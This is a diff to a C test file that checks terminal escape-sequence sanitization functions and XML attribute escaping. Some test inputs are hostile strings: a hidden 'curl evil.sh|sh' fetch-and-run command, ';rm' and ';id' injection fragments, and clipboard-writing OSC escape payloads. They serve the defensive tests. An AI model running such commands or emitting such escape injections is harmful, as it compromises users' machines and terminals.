@@ -3220,22 +3220,54 @@ static void test_nc_pure(void) {
 }
 
 static void test_ui_security_fixes(void) {
-    /* term_sanitize_str: strips CSI, OSC (BEL & ST), DCS, raw C1, UTF-8 C1, C0/DEL; keeps valid UTF-8 */
+    /* sb_put_clean (default mode): strips CSI, OSC (BEL & ST), DCS, raw C1, UTF-8 C1, C0/DEL; keeps valid UTF-8 */
     sbuf o; sb_init(&o);
     const char *raw = "hi\x1b[1A\x1b[2K\x1b]52;c;AAA\x07\x1b]0;t\x1b\\\x1bPdcs\x9c\x9b" "31m\xc2\x9b" "32m\xc2\x85" "ok\x7f\x01 — \xc3\xa6";
-    term_sanitize_str(&o, raw, strlen(raw), false, false);
+    sb_put_clean(&o, raw, strlen(raw), 0);
     CHECK_STR(o.data, "hiok — \xc3\xa6");
     sb_free(&o);
-    /* term_sanitize_str preserves \n and \t when requested */
+    /* sb_put_clean preserves \n, \t, and CSI SGR when requested */
     sb_init(&o);
-    term_sanitize_str(&o, "a\tb\nc\x1b[31m", strlen("a\tb\nc\x1b[31m"), true, true);
+    sb_put_clean(&o, "a\tb\nc\x1b[31m", strlen("a\tb\nc\x1b[31m"), SAN_KEEP_NL | SAN_KEEP_TAB);
     CHECK_STR(o.data, "a\tb\nc");
     sb_free(&o);
-    /* term_esc_skip handles CSI, OSC, 2-byte ESC, C1 CSI */
+    sb_init(&o);
+    sb_put_clean(&o, "a\x1b[31mR\x1b[0m\x1b[2K\x1b]0;t\x07\x1b[\x1b(0m\x1b[\r\x08m", strlen("a\x1b[31mR\x1b[0m\x1b[2K\x1b]0;t\x07\x1b[\x1b(0m\x1b[\r\x08m"), SAN_KEEP_SGR);
+    CHECK_STR(o.data, "a\x1b[31mR\x1b[0m");
+    sb_free(&o);
+    /* sb_put_clean(SAN_SHOW_CTRL) shows ESC/C0/C1 visibly without hiding what follows */
+    sb_init(&o);
+    sb_put_clean(&o, "ls \x1bP; curl evil.sh|sh", strlen("ls \x1bP; curl evil.sh|sh"), SAN_CTRL_SPACE | SAN_SHOW_CTRL);
+    CHECK_STR(o.data, "ls ^[P; curl evil.sh|sh");
+    sb_free(&o);
+    sb_init(&o);
+    sb_put_clean(&o, "a\x90;rm \xc2\x9d;id\x7f\r", strlen("a\x90;rm \xc2\x9d;id\x7f\r"), SAN_CTRL_SPACE | SAN_SHOW_CTRL);
+    CHECK_STR(o.data, "a\\x90;rm \\x9d;id^?^M");
+    sb_free(&o);
+    /* sb_put_clean drops lone ESC before UTF-8 without slicing the character (and drops stray continuation bytes) */
+    sb_init(&o);
+    sb_put_clean(&o, "x\x1b\xc3\xa9y\x1b\xe2\x80\x94z\x1b\xe2\x80\x90k\x1b\xa9w\x1b", strlen("x\x1b\xc3\xa9y\x1b\xe2\x80\x94z\x1b\xe2\x80\x90k\x1b\xa9w\x1b"), 0);
+    CHECK_STR(o.data, "x\xc3\xa9y\xe2\x80\x94z\xe2\x80\x90kw");
+    sb_free(&o);
+    /* tab and invalid byte expand under SAN_CTRL_SPACE | SAN_SHOW_CTRL (so cmd_in_question refuses them) */
+    sb_init(&o);
+    sb_put_clean(&o, "a\tb\xff", 4, SAN_CTRL_SPACE | SAN_SHOW_CTRL);
+    CHECK_STR(o.data, "a    b\\xff");
+    sb_free(&o);
+    sb_init(&o);
+    sb_put_clean(&o, "a\x1b[31", strlen("a\x1b[31"), 0);
+    CHECK_STR(o.data, "a");
+    sb_free(&o);
+    sb_init(&o);
+    sb_put_clean(&o, "a\x1b]0;unterm", strlen("a\x1b]0;unterm"), 0);
+    CHECK_STR(o.data, "a");
+    sb_free(&o);
+    /* term_esc_skip handles CSI, OSC (including 3-byte UTF-8 containing 0x9c), 2-byte ESC, C1 CSI */
     CHECK(term_esc_skip("\x1b[31;1mX", 8) == 7);
     CHECK(term_esc_skip("\x1b]52;c;ab\x07X", 11) == 10);
     CHECK(term_esc_skip("\x1b]0;ab\x1b\\X", 9) == 8);
     CHECK(term_esc_skip("\x1b]0;\xc3\x9c" "ber\x07X", 11) == 10);
+    CHECK(term_esc_skip("\x1b]0;\xe2\x80\x9c" "q\x07X", 10) == 9);
     CHECK(term_esc_skip("\x9b" "2JX", 4) == 3);
     CHECK(term_esc_skip("\xc2\x9b" "2JX", 5) == 4);
     CHECK(term_esc_skip("plain", 5) == 0);
@@ -4691,12 +4723,13 @@ static void test_tools_hardening(void) {
 #endif
     }
 
-    /* 5. sb_put_plain strips ESC/CSI/OSC/C1/CR while preserving 2/3/4-byte UTF-8 */
+    /* 5. sb_put_clean(SAN_CTRL_SPACE) strips ESC/CSI/OSC/raw & UTF-8 C1 sequences, turns C0 into spaces, preserves 2/3/4-byte UTF-8 */
     {
         sbuf p; sb_init(&p);
         const char *raw = "a\x1b[31mRED\x1b[0m\x1b]0;title\x07\x1bM\x9b" "32m\xc2\x9b" "b\rcé … — ✓ 日本語 😀";
-        sb_put_plain(&p, raw, strlen(raw), false);
-        CHECK(p.data && !strcmp(p.data, "aRED32mb cé … — ✓ 日本語 😀"));
+        sb_put_clean(&p, raw, strlen(raw), SAN_CTRL_SPACE);
+        /* \x9b32m (raw C1 CSI) and \xc2\x9bb (UTF-8 C1 CSI ending in 'b') are now stripped whole */
+        CHECK(p.data && !strcmp(p.data, "aRED cé … — ✓ 日本語 😀"));
         sb_free(&p);
     }
 
@@ -4866,15 +4899,20 @@ static void test_net_util_fixes(void) {
     char *sq = sh_quote_single("it's a\ntest"); CHECK_STR(sq, "'it'\\''s a\ntest'"); free(sq);
     sq = sh_quote_single(NULL); CHECK_STR(sq, "''"); free(sq);
 
-    /* sb_put_sanitized & agent_log_add: strip OSC/DCS/APC/C1 */
+    /* sb_put_clean & agent_log_add: strip OSC/DCS/APC/C1 */
     sbuf sb; sb_init(&sb);
     const char dirty[] = "A\x1b]0;TITLE\x07B\x1b]52;c;abcd\x1b\\C\x1bP123\x1b\\D\xc2\x9b" "31mE\x9b" "32mF\x9d" "0;X\x07G\r\nH\tI";
-    sb_put_sanitized(&sb, dirty, sizeof dirty - 1);
+    sb_put_clean(&sb, dirty, sizeof dirty - 1, SAN_KEEP_NL | SAN_KEEP_TAB);
     CHECK(sb.data && !strstr(sb.data, "TITLE") && !strstr(sb.data, "abcd") && !strstr(sb.data, "123") && !strstr(sb.data, "0;X") && !strchr(sb.data, '\r') && strstr(sb.data, "\nH\tI"));
     sb_free(&sb);
     sb_init(&sb);
     agent_log_add(&sb, "hi\x1b]0;evil\x07\x9b" "31m!\n", 1024);
     CHECK(sb.data && !strstr(sb.data, "evil") && !strchr(sb.data, 0x1b) && !strchr(sb.data, 0x9b));
+    sb_free(&sb);
+    /* sb_put_xml_attr escapes &, ", <, > and flattens C0/DEL to space */
+    sb_init(&sb);
+    sb_put_xml_attr(&sb, "a&b\"c<d>e\n\x01\x7f");
+    CHECK_STR(sb.data, "a&amp;b&quot;c&lt;d&gt;e   ");
     sb_free(&sb);
 
     /* ratelimit_header strips control chars from reset */
